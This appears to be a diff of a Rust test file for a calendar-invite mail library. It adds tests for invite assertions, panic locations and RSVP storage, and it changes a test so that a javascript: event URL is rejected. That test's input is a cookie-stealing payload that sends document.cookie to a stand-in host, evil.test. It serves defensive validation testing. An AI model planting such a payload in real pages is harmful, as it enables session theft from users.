@@ -3,8 +3,8 @@
 
 mod common;
 
-use common::{cluster, golden};
-use laravel::mail;
+use common::{Guest, cluster, golden};
+use laravel::mail::{self, Message};
 use laravel::time::{Timestamp, ToSpan};
 use laravel_calendar::{Error, Event, Invite, InviteAssertions, Method, Reply, Rsvp};
 
@@ -287,6 +287,120 @@ async fn the_assertions_say_what_was_sent_when_they_fail() {
         .await;
 }
 
+#[laravel::test]
+async fn the_assertions_see_an_invite_attached_to_an_email_of_your_own() {
+    let cluster = cluster(1).await;
+    cluster
+        .on(0, async || {
+            let fake = mail::fake();
+            let invite = Invite::request(&launch()).await.unwrap();
+            mail::to("ann@example.com")
+                .send(
+                    Message::new()
+                        .subject("Your tickets")
+                        .attach(invite.attachment()),
+                )
+                .await
+                .unwrap();
+            let cancel = Invite::cancel(&launch()).await.unwrap();
+            mail::to("bo@example.com")
+                .queue(
+                    Message::new()
+                        .subject("Your refund")
+                        .attach(cancel.attachment()),
+                )
+                .await
+                .unwrap();
+
+            fake.assert_invited("ann@example.com", |invite| {
+                (invite.summary(), invite.uid(), invite.sequence())
+                    == ("Launch", "launch-2026@acme.test", 0)
+                    && invite.calendar().events()[0].get("LOCATION") == Some("Main hall")
+            })
+            .assert_cancelled("bo@example.com", |invite| invite.sequence() == 1)
+            .assert_not_invited("bo@example.com")
+            .assert_not_cancelled("ann@example.com");
+        })
+        .await;
+}
+
+/// Where the assertion that `assert` makes panics.
+fn panics_at(assert: impl FnOnce()) -> String {
+    let at = std::sync::Arc::new(std::sync::Mutex::new(String::new()));
+    let (seen, this) = (at.clone(), std::thread::current().id());
+    let before = std::panic::take_hook();
+    std::panic::set_hook(Box::new(move |info| {
+        if std::thread::current().id() == this {
+            *seen.lock().unwrap() = info.location().unwrap().to_string();
+        }
+    }));
+    let failed = std::panic::catch_unwind(std::panic::AssertUnwindSafe(assert)).is_err();
+    std::panic::set_hook(before);
+    assert!(failed, "the assertion passed");
+    at.lock().unwrap().clone()
+}
+
+#[laravel::test]
+async fn a_failed_assertion_points_at_the_test() {
+    let cluster = cluster(1).await;
+    cluster
+        .on(0, async || {
+            let fake = mail::fake();
+            mail::send(Invite::request(&launch()).await.unwrap())
+                .await
+                .unwrap();
+            let places = [
+                panics_at(|| {
+                    fake.assert_invited("cy@example.com", |_| true);
+                }),
+                panics_at(|| {
+                    fake.assert_cancelled("ann@example.com", |_| true);
+                }),
+                panics_at(|| {
+                    fake.assert_not_invited("ann@example.com");
+                }),
+                panics_at(|| {
+                    mail::fake()
+                        .assert_not_cancelled("ann@example.com")
+                        .assert_invited("ann@example.com", |_| false);
+                }),
+            ];
+            for at in places {
+                assert!(at.starts_with(&format!("{}:", file!())), "{at}");
+            }
+        })
+        .await;
+}
+
+#[laravel::test]
+async fn an_answer_is_a_column_as_it_is() {
+    let cluster = cluster(1).await;
+    cluster
+        .on(0, async || {
+            let reply = Reply::parse(
+                "BEGIN:VCALENDAR\r\nMETHOD:REPLY\r\nBEGIN:VEVENT\r\nUID:launch-2026@acme.test\r\n\
+                 ATTENDEE;PARTSTAT=TENTATIVE:mailto:ann@example.com\r\nEND:VEVENT\r\nEND:VCALENDAR\r\n",
+            )
+            .unwrap();
+            let guest = Guest::create()
+                .email(&reply.attendee)
+                .rsvp(reply.rsvp)
+                .await
+                .unwrap();
+            let maybe = Guest::query()
+                .filter(Guest::rsvp.eq(Rsvp::Tentative))
+                .first_or_fail()
+                .await
+                .unwrap();
+            assert_eq!((maybe.id, maybe.rsvp), (guest.id, Rsvp::Tentative));
+            let stored: Vec<String> = laravel::db::table("guests").pluck("rsvp").await.unwrap();
+            assert_eq!(stored, ["tentative"], "as JSON and forms have it");
+            let unanswered = Guest::create().email("bo@example.com").await.unwrap();
+            assert_eq!(unanswered.rsvp, Rsvp::NeedsAction);
+        })
+        .await;
+}
+
 #[test]
 fn replies_from_gmail_and_outlook_read_as_an_answer() {
     let fixture = |name: &str| {
@@ -386,10 +500,14 @@ async fn the_invite_links_only_to_a_web_page() {
     cluster
         .on(0, async || {
             let event = launch().url("javascript:fetch('https://evil.test/'+document.cookie)");
-            let email = mail::render(Invite::request(&event).await.unwrap()).unwrap();
-            let html = email.html().unwrap();
-            assert!(!html.contains("javascript:"), "{html}");
-            assert!(!email.text().unwrap().contains("javascript:"));
+            let error = Invite::request(&event).await.unwrap_err();
+            assert!(
+                matches!(error.downcast_ref::<Error>(), Some(Error::BadUrl { .. })),
+                "{error}"
+            );
+            let page = launch().url("https://acme.test/launch");
+            let email = mail::render(Invite::request(&page).await.unwrap()).unwrap();
+            assert!(email.html().unwrap().contains("https://acme.test/launch"));
         })
         .await;
 }
